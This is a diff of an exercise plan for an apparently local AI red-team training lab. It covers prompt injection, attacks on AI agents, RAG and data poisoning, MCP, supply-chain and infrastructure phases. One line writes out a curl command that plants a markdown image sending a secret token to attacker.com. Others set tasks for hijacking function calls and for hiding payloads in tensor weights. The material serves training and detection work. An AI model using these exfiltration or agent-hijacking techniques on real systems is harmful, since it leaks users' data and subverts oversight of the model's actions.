@@ -231,7 +231,7 @@ Reset between phases: `docker compose -f docker-compose.darkai-v1.yml down -v` (
 ### EX-P0-032 — technique-reference Module3 intro (red team ML systems)
 - [ ] **Status:** not started
 
-- **Read:** `3. Introduction to Red Teaming AI.md` §Introduction through §ML OWASP Top 10
+- **Read:** Public framework references (`Ref/ref_course_sources.md`) — Introduction through ML OWASP Top 10 topics
 - **Do:** Map ML01–ML08 to future phases (table).
 - **Deliverable:** `phases/p0/artifacts/ml-owasp-phase-map.md`
 
@@ -241,7 +241,7 @@ Reset between phases: `docker compose -f docker-compose.darkai-v1.yml down -v` (
 
 # P1 — Reconnaissance (framework-mapped Ch2 + technique-reference Module3 TTPs)
 
-**Enable:** same core profile. **Read:** `Ch2-Reconnaissance-for-AI-Targets.md`
+**Enable:** same core profile. **Read:** Public framework references (`Ref/ref_course_sources.md`) — Reconnaissance for AI targets
 
 ### EX-P1-001 — AI system attack surfaces
 - [ ] **Status:** not started
@@ -348,7 +348,7 @@ Reset between phases: `docker compose -f docker-compose.darkai-v1.yml down -v` (
 
 # P2 — Attacking AI Agents (framework-mapped Ch3 + technique-reference Module4–5)
 
-**Read:** `Ch3-Attacking-AI-Agents.md`, `4. Prompt Injection Attacks.md`, `5. LLM Output Attacks.md`
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Attacking AI agents; Prompt Injection Attacks; LLM Output Attacks
 
 **Lab:** **LAB-01** complete, **LAB-02** logging, start **LAB-04** memory, **LAB-10** sinks.
 
@@ -398,7 +398,7 @@ Reset between phases: `docker compose -f docker-compose.darkai-v1.yml down -v` (
 | - [ ] **EX-P2-030** | Code injection | Explain how unescaped JSON/code from LLM leads to RCE if evaluated |
 | - [ ] **EX-P2-031** | Function calling abuse | Demonstrate hijacking model actions to execute unauthorized tools |
 | - [ ] **EX-P2-032** | Excessive agency | Analyze how excessive permissions (e.g. file read/write) expand attack surface |
-| - [ ] **EX-P2-033** | Markdown exfiltration | Exfiltrate data via image source in markdown render: `curl "http://localhost:8400/markdown?text=%21%5Bexfil%5D%28http%3A%2F%2Fattacker.com%2F%3Fdata%3Dleak%29"` |
+| - [ ] **EX-P2-033** | Markdown exfiltration | Exfiltrate data via image source in markdown render: `curl "http://localhost:8400/markdown?text=%21%5Bexfil%5D%28http%3A%2F%2Fattacker.com%2F%3Fleak%3Dsecret_token%29"` |
 | - [ ] **EX-P2-034** | Hallucinations — security impact | Document fake CVE example |
 | - [ ] **EX-P2-035** | Abuse / misinformation | Policy test only in lab |
 | - [ ] **EX-P2-036** | Output mitigations | Implement output encoding in sink app |
@@ -498,7 +498,7 @@ system/developer instructions, tool schemas, and retrieved policy text
 
 # P3 — Multi-Agent & A2A (framework-mapped Ch4)
 
-**Read:** `Ch4-Attacking-MultiAgent-Systems-and-A2A-Protocol.md`  
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Attacking Multi-Agent Systems & A2A Protocol  
 **Lab:** **LAB-05** — `docker compose --profile p3plus up -d darkai-agents`
 
 | ID | Section | Do | Observation | Deliverable |
@@ -607,7 +607,7 @@ Cross-reference with network logs to prove the impersonation.
 
 # P4 — RAG pipelines (framework-mapped Ch5 + technique-reference Module6 data)
 
-**Read:** `Ch5-Exploiting-RAG-Pipelines.md`, `6. AI Data Attacks.md` (pipeline stages p1–p6 in OCR text)  
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Exploiting RAG Pipelines; AI Data Attacks (pipeline stages p1–p6)  
 **Lab:** **LAB-03** RAG app + ingest API
 
 | ID | Topic | Do |
@@ -698,7 +698,7 @@ attacks" using `tools/data-attacks/poison_demo.py`.
 
 **Setup (one-time):**
 ```bash
-docker exec darkai-ops pip install scikit-learn matplotlib
+docker exec darkai-ops python -m pip install --break-system-packages scikit-learn matplotlib
 ```
 
 **EX-P4-017 — Label flipping:**
@@ -747,8 +747,8 @@ targets per technique-reference Module 6's pipeline model.
 
 # P5 — Embeddings (framework-mapped Ch6)
 
-**Read:** `Ch6-Attacking-Embeddings.md`  
-**Lab:** **LAB-07** Chroma collections on `darkai-llm`
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Attacking Embeddings  
+**Lab:** **LAB-07** Chroma collections on `darkai-rag`
 
 | ID | Section | Do |
 |----|---------|-----|
@@ -767,7 +767,7 @@ targets per technique-reference Module 6's pipeline model.
 
 # P6 — MCP & tool surfaces (framework-mapped Ch7 + technique-reference Module7)
 
-**Read:** `Ch7-Attacking-MCP-and-Tool-Surfaces.md`, technique-reference Module7 (MCP, LFI CVEs, rogue actions)  
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Attacking MCP and Tool Surfaces; technique-reference Module7 (MCP, LFI CVEs, rogue actions)  
 **Lab:** **LAB-06** MCP server
 
 | ID | Topic | Do |
@@ -883,7 +883,7 @@ framework-mapped Ch7 §"Why `{{ 7*7 }}` fails".)
 
 # P7 — Supply chain (framework-mapped Ch8 + technique reference ML06)
 
-**Read:** `Ch8-Supply-Chain-Attacks-on-AIML-Systems.md`  
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Supply Chain Attacks on AI/ML Systems  
 **Lab:** `docker compose --profile p7plus up -d darkai-infra` (Gitea)
 
 | ID | Section | Do |
@@ -911,7 +911,7 @@ flipping the least-significant mantissa bits changes each value by ~1.5e-8 —
 statistically inconspicuous, perfect for hiding payloads.
 
 ```bash
-docker exec darkai-ops pip install numpy
+docker exec darkai-ops python -m pip install --break-system-packages numpy
 docker exec darkai-ops python /workspace/tools/data-attacks/tensor_stego.py \
   encode --payload "DARKAI{stego_canary_42}" \
          --elements 1024 --lsbs 2 \
@@ -990,7 +990,7 @@ artifact signatures, re-review on update).
 
 # P8 — AI infrastructure (framework-mapped Ch9 + technique-reference Module7 + technique-reference Module8 evasion)
 
-**Read:** `Ch9-AI-Infrastructure-and-Deployment-Exploits.md`, technique-reference Module7 (Attacking AI — Application and System), `8. AI Evasion - Foundations.md`
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — AI Infrastructure and Deployment Exploits; technique-reference Module7 (Attacking AI — Application and System); AI Evasion — Foundations
 **Profile:** `p8plus` (adds vulnerable ML-service stubs — TorchServe + MLflow)
 
 | ID | Topic | Do |
@@ -1102,8 +1102,8 @@ The response should contain:
 
 ```powershell
 .\scripts\detect.ps1 -Tail 10
-# cadre-darkai-015 (agent_register) fires from the registration you just did;
-# model_register + mgmt_api_access audit events show the full chain.
+# cadre-darkai-019 (mgmt_api_access) fired on the /management enumeration and
+# cadre-darkai-018 (model_register) on the upload above — together they show the chain.
 # NOTE: cadre-darkai-014 (inference burst) needs actual /predict calls — add one
 # first if you want it to fire: curl -s -X POST http://localhost:8081/predict -H "Content-Type: application/json" -d '{"features":[0.4,0.2]}'
 .\scripts\audit-query.ps1 -Service darkai-torchserve -Tail 10
@@ -1138,7 +1138,7 @@ sponge, ShellTorch, MLflow LFI/SSRF} documented; vulnerable services torn down.
 
 # P9 — Threat modeling (framework-mapped Ch10)
 
-**Read:** `Ch10-Threat-Modeling-for-AIEnabled-Targets.md`
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Threat Modeling for AI-Enabled Targets
 
 | ID | Section | Do |
 |----|---------|-----|
@@ -1155,7 +1155,7 @@ sponge, ShellTorch, MLflow LFI/SSRF} documented; vulnerable services torn down.
 
 # P10 — Capstone (framework-mapped Ch11)
 
-**Read:** `Ch11-Assembling-The-Pieces-Capstone-Red-Team.md`  
+**Read:** Public framework references (`Ref/ref_course_sources.md`) — Assembling the Pieces: Capstone Red Team  
 **Lab:** capstone compose override + **LAB-12** (CADRE AD bridge if approved)
 
 | ID | Section | Do |
